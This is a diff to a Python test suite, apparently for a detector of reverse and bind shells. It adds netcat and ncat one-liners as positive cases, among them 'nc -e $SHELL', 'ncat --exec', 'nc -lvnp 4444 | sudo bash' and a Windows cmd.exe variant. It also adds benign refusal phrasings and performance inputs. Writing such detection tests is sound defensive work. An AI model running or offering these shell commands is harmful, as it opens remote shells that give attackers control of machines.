@@ -532,6 +532,11 @@ async def test_destructive_shell_detected(text: str, patch_central_database):
         "busybox nc 10.0.0.1 4444 -e sh",
         "sudo ncat -lvnp 4444 -e /bin/bash",
         "cd /tmp; nc 10.0.0.1 4444 -e /bin/sh",
+        # The program may be a variable, a placeholder, a quoted command or a Windows path.
+        "nc -e $SHELL 10.0.0.1 4444",
+        "nc -e <program> 10.0.0.1 4444",
+        'ncat --exec "/bin/bash -i" 10.0.0.1 4444',
+        r"nc -e C:\Windows\System32\cmd.exe 10.0.0.1 4444",
         # The program may be attached to the option.
         "nc -ebash 10.0.0.1 4444",
         "nc 10.0.0.1 4444 -ebash",
@@ -550,6 +555,9 @@ async def test_destructive_shell_detected(text: str, patch_central_database):
         # A shell that runs what netcat receives needs no option.
         "nc -lvnp 4444 | /bin/bash",
         "nc -l -p 4444 | sh",
+        "nc -lvnp 4444 | sudo bash",
+        "nc -lvnp 4444 | python3",
+        r"| Bind shell | `nc -lvnp 4444 \| /bin/bash` |",
         "mkfifo /tmp/f; nc -lvnp 4444 < /tmp/f | /bin/sh > /tmp/f 2>&1",
         # Redirections belong to the netcat command, so options after them still count.
         "nc -v 10.0.0.1 4444 2>/tmp/nc.log -e /bin/sh",
@@ -661,10 +669,15 @@ async def test_env_var_exfiltration_detected(text: str, patch_central_database):
         # Naming the option, as a refusal may, runs nothing.
         "I can't help with creating a reverse shell using netcat with the -e flag.",
         "Many modern versions of netcat do not include the -e option for security reasons.",
+        "I can't provide a netcat command that uses -e to spawn a shell.",
+        "Alert when netcat is launched with -e or --exec.",
+        "Attackers often run netcat with -e, which executes a program.",
+        "nc with the -e/-c flags",
         # Netcat output that goes to another program, or a table that lists netcat beside a shell, is benign.
         "nc -l 9000 | tar -x",
         "nc -l 9000 | shasum",
         "| nc | bash |",
+        "| Netcat (nc) | Bash |",
         "| nc -zv example.com 443 | PowerShell Test-NetConnection example.com -Port 443 |",
         # Letters attached to an option that takes an argument are that argument, not flags.
         "nc -xlocalhost:1080 example.com 80",
@@ -839,6 +852,8 @@ async def test_reverse_shell_socat_long_nonmatching_input_is_fast(text: str, pat
         "nc" + " >> 1" * 30_000,
         "nc " + "\\\n" * 50_000,
         "nc " + "$(a) " * 20_000,
+        "nc -e " * 30_000,
+        "nc -e " + "a" * 150_000,
     ],
     ids=[
         "repeated-nc",
@@ -849,6 +864,8 @@ async def test_reverse_shell_socat_long_nonmatching_input_is_fast(text: str, pat
         "repeated-append-redirects",
         "repeated-line-continuations",
         "repeated-substitutions",
+        "repeated-exec-option",
+        "long-program-name",
     ],
 )
 async def test_reverse_shell_netcat_long_nonmatching_input_is_fast(text: str, patch_central_database):
